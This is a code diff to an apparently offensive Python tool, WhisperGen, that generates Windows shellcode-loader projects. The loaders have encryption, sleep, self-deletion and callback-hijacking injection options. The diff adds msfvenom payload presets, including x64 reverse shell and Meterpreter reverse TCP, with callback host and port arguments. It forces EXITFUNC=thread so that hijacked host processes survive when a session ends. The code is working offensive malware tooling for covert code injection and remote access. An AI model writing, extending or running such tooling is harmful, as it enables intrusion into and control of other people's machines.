@@ -326,6 +326,10 @@ def template_commit():
 # Generation.
 
 
+# set by main() when --preset is used, recorded in the build manifest
+PRESET_USED = (None, None, None)
+
+
 def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
              strip_dbg=False, randomize_tokens=False, no_rwx_reuse=False,
              no_hardened_children=False, slot="peb-spare", toolset="v145"):
@@ -589,6 +593,9 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
         "nonce_hex": nonce.hex() if nonce else None,
         "payload_sha256": hashlib.sha256(payload).hexdigest(),
         "payload_size": len(payload),
+        "preset": PRESET_USED[0],
+        "lhost": PRESET_USED[1],
+        "lport": PRESET_USED[2],
         "flags": {
             "sleep_ms": sleep_ms,
             "self_delete": self_delete,
@@ -689,6 +696,40 @@ def selftest():
 # CLI.
 
 
+# ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
+# Built-in payload presets (rendered by msfvenom at generation time).
+#
+# Every preset forces EXITFUNC=thread: payloads injected via callback hijacking must never
+# call ExitProcess, or they take down the innocent host process when the session ends.
+
+PRESETS = {
+    "cmd":       {"p": "windows/x64/exec", "opts": ["CMD=cmd.exe"]},
+    "calc":      {"p": "windows/x64/exec", "opts": ["CMD=calc.exe"]},
+    "messagebox": {"p": "windows/x64/messagebox",
+                   "opts": ["TEXT=Hello from WhisperGen!", "TITLE=WhisperGen", "ICON=INFORMATION"]},
+    "shell_reverse_tcp": {"p": "windows/x64/shell_reverse_tcp", "reverse": True},
+    "meterpreter_reverse_tcp": {"p": "windows/x64/meterpreter_reverse_tcp", "reverse": True},
+}
+
+
+def build_preset(name, lhost, lport):
+    """Render a preset payload via msfvenom. Reverse presets need an explicit --lhost."""
+    spec = PRESETS[name]
+    if spec.get("reverse"):
+        if not lhost:
+            raise SystemExit("[!] reverse preset needs --lhost (the address the payload calls back to)")
+        spec = dict(spec, opts=spec.get("opts", []) + [f"LHOST={lhost}", f"LPORT={lport}"])
+    argv = ["msfvenom", "-p", spec["p"], "EXITFUNC=thread", *spec.get("opts", []), "-f", "raw"]
+    try:
+        r = subprocess.run(argv, capture_output=True)
+    except FileNotFoundError:
+        raise SystemExit("[!] msfvenom not found on PATH - install metasploit-framework "
+                         "or pass a raw shellcode file instead")
+    if r.returncode != 0 or not r.stdout:
+        raise SystemExit(f"[!] msfvenom failed ({r.returncode}): {r.stderr.decode(errors='replace').strip()}")
+    return r.stdout
+
+
 def parse_args(argv=None):
     ap = argparse.ArgumentParser(
         description=BANNER,
@@ -718,6 +759,13 @@ def parse_args(argv=None):
                     help="APC scratch slot option (default: peb-spare)")
     ap.add_argument("--toolset", default="v145", metavar="VER",
                     help="MSVC platform toolset for the generated project: v143 = VS2022, v145 = VS2026 (default: v145)")
+    ap.add_argument("--preset", choices=sorted(PRESETS), metavar="NAME", default=None,
+                    help=f"generate the payload with msfvenom instead of reading a file: {', '.join(sorted(PRESETS))}"
+                         " (reverse presets need --lhost/--lport)")
+    ap.add_argument("--lhost", default=None, metavar="IP",
+                    help="callback address for reverse presets (required with --preset shell_reverse_tcp / meterpreter_reverse_tcp)")
+    ap.add_argument("--lport", type=int, default=4444, metavar="PORT",
+                    help="callback port for reverse presets (default: 4444)")
     ap.add_argument("--build", action="store_true",
                     help="run build.ps1 via powershell after generation")
     ap.add_argument("--selftest", action="store_true",
@@ -733,14 +781,22 @@ def main(argv=None):
 
     if args.sleep < 0:
         ap.error("--sleep must be >= 0")
-    if args.payload is None:
-        ap.error("payload file is required (positional PAYLOAD)")
-    try:
-        payload = Path(args.payload).read_bytes()
-    except OSError as e:
-        ap.error(f"cannot read payload file {args.payload}: {e}")
-    if not payload:
-        ap.error("payload file is empty")
+    if args.preset:
+        if args.payload:
+            ap.error("give either a PAYLOAD file or --preset, not both")
+        payload = build_preset(args.preset, args.lhost, args.lport)
+        global PRESET_USED
+        PRESET_USED = (args.preset, args.lhost, args.lport)
+        print(f"[+] Built '{args.preset}' preset via msfvenom: {len(payload)} bytes")
+    else:
+        if args.payload is None:
+            ap.error("payload file is required (positional PAYLOAD), or use --preset")
+        try:
+            payload = Path(args.payload).read_bytes()
+        except OSError as e:
+            ap.error(f"cannot read payload file {args.payload}: {e}")
+        if not payload:
+            ap.error("payload file is empty")
 
     out = Path(args.out) if args.out else Path.cwd() / args.name
     if out.exists():
